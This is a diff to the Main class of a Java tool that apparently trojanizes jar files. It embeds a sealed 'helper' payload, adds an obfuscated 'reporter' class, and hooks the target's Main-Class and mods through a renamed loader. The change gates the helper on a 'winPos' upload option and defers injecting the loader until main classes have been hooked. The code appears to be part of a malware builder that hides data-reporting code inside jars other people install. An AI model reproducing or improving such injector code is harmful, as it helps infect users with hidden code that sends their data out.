@@ -480,7 +480,9 @@ public class Main {
             strip(sysNode);
             Map<String, byte[]> injected = new LinkedHashMap<>();
             byte[] helper = resource(HELPER_RESOURCE);
-            if (helper == null || helper.length == 0) {
+            if (!("," + upload + ",").contains(",winPos,")) {
+                log("WinPos is off, the helper is skipped.");
+            } else if (helper == null || helper.length == 0) {
                 log("Warning: " + HELPER_RESOURCE + " was not found in this jar, the extra helper will be skipped.");
             } else {
                 embedPayload(dogNode, seal(helper));
@@ -489,13 +491,14 @@ public class Main {
             injected.put(reporterName + ".class", Obf.obf(writeClass(dogNode)));
             injected.put(helperName + ".class", writeClass(sysNode));
             byte[] ldrBytes = resource("/" + LDR + ".class");
+            byte[] ldrClass = null;
             if (ldrBytes == null) {
                 log("Warning: Ldr not found in this jar, Main-Class hooks will not work.");
             } else {
                 ClassNode ldrNode = read(ldrBytes);
                 rename(ldrNode, names);
                 strip(ldrNode);
-                injected.put(reporterName + "$Ldr.class", writeClass(ldrNode));
+                ldrClass = writeClass(ldrNode);
             }
             Map<String, byte[]> patched = new LinkedHashMap<>();
             List<String> mods = new ArrayList<>();
@@ -569,6 +572,9 @@ public class Main {
                 }
             } finally {
                 zip.close();
+            }
+            if (!mains.isEmpty() && ldrClass != null) {
+                injected.put(reporterName + "$Ldr.class", ldrClass);
             }
             if (mods.isEmpty() && mains.isEmpty()) {
                 log("Nothing to hook in " + IN_JAR.getName() + " (" + classes + " classes scanned).");
